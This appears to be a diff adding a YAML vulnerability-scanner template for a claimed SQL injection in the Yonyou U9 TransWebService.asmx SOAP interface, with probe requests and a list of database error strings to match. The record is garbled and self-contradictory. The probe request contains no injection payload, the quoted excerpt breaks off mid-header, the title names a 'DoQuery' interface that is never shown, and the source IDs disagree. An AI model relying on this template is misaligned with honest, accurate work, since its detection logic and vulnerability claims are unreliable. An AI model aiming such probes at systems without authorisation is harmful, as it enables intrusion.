@@ -1,0 +1,152 @@
+Id:
+VulnIde: 'vuln-Tss-6872'
+Name: '用友U9系统DoQuery接口存在SQL注入-242'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/U9C/CS/Office/TransWebService.asmx'
+    Headers: |-
+      Content-Type: text/xml; charset=utf-8
+      SOAPAction: "http://tempuri.org/GetToken"
+    PostData: |-
+      <?xml version="1.0" encoding="utf-8"?>
+      <soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+      <soap:Body>
+      <GetToken xmlns="http://tempuri.org/">
+      <endId>000</endId>
+      </GetToken>
+      </soap:Body>
+      </soap:Envelope>
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】用友U9系统DoQuery接口存在SQL注入-242
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E用友U9系统DoQuery接口存在SQL注入%3C/h1%3E
+  %3Cp%3E漏洞类型: SQL注入%3Cbr%3E
+  涉及版本: 未知%3Cbr%3E
+  利用路径: /U9C/CS/Office/TransWebService.asmx%3Cbr%3E
+  详情%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /U9C/CS/Office/TransWebService.asmx HTTP/1.1
+  Host: 
+  Content-Type: text/xml; charset=utf-8
+  Content-Length: 309
+  SOAPAction: "http://tempuri.org/GetEnterprise"
+  <?xml version="1.0" encoding="utf-8"?>
+  <soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+   <soap:Body>
+   <GetEnterprise xmlns="http://tempuri.org/" />
+   </soap:Body>
+  </soap:Envelope>
+  POST /U9C/CS/Office/TransWebService.asmx HTTP/1.1
+  Host: 
+  Content-Type: text/xml; charset=utf-8
+  Content-Length: 345
+  SOAPAction: "http://tempuri.org/GetToken"
+  <?xml version="1.0" encoding="utf-8"?>
+  <soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+   <soap:Body>
+   <GetToken xmlns="http://tempuri.org/">
+   <endId>000</endId>
+   </GetToken>
+   </soap:Body>
+  </soap:Envelope>
+  POST /U9C/CS/Office/TransWebService.asmx HTTP/1.1
+  Host: 
+  Content-Typ
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-16531）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=116531
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友U9系统DoQuery接口存在SQL注入-242
+    Description: |
+      【语料描述】用友U9系统DoQuery接口存在SQL注入-242
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E用友U9系统DoQuery接口存在SQL注入%3C/h1%3E
+      %3Cp%3E漏洞类型: SQL注入%3Cbr%3E
+      涉及版本: 未知%3Cbr%3E
+      利用路径: /U9C/CS/Office/TransWebService.asmx%3Cbr%3E
+      详情%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /U9C/CS/Office/TransWebService.asmx HTTP/1.1
+      Host: 
+      Content-Type: text/xml; charset=utf-8
+      Content-Length: 309
+      SOAPAction: "http://tempuri.org/GetEnterprise"
+      <?xml version="1.0" encoding="utf-8"?>
+      <soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+       <soap:Body>
+       <GetEnterprise xmlns="http://tempuri.org/" />
+       </soap:Body>
+      </soap:Envelope>
+      POST /U9C/CS/Office/TransWebService.asmx HTTP/1.1
+      Host: 
+      Content-Type: text/xml; charset=utf-8
+      Content-Length: 345
+      SOAPAction: "http://tempuri.org/GetToken"
+      <?xml version="1.0" encoding="utf-8"?>
+      <soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+       <soap:Body>
+       <GetToken xmlns="http://tempuri.org/">
+       <endId>000</endId>
+       </GetToken>
+       </soap:Body>
+      </soap:Envelope>
+      POST /U9C/CS/Office/TransWebService.asmx HTTP/1.1
+      Host: 
+      Content-Typ
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-16531）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-16531)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-16531). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
